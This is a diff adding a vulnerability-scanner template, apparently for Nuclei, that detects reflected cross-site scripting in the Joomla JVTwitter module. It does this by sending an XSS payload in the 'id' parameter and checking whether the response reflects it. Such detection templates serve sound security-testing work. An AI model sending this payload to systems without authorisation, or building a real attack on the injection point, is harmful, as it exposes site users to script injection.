@@ -1,0 +1,26 @@
+id: joomla-jvtwitter-xss
+info:
+  name: Joomla JVTwitter - Cross-Site Scripting
+  severity: medium
+  tags:
+  - joomla
+  - jvtwitter
+  - xss
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/modules/mod_jvtwitter/jvtwitter.php?id=%22%3E%3Cimg%20src=x%20onerror=prompt(document.domain);%3E'
+  - '{{BaseURL}}/modules/mod_jvtwitter/jvtwitter.php?id='
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - status_code_1 == 200
+    - contains(content_type_1, "text/html")
+    - contains(body_1, "><img src=x onerror=prompt(document.domain)")
+    - contains(body_2,"{\"rs\":\"0")
+    condition: and
+fingerprint:
+  technologies:
+  - joomla
